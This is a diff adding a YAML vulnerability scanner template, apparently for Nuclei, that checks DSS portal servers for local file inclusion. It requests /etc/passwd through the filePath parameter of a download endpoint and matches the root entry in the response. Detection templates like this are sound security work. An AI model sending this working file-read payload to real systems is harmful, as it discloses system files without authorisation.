@@ -1,0 +1,23 @@
+id: dss-download-fileread
+info:
+  name: DSS Download - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - dss
+  - lfr
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/portal/attachment_downloadByUrlAtt.action?filePath=file:///etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:[x*]:0:0:'
+  - type: status
+    status:
+    - 200
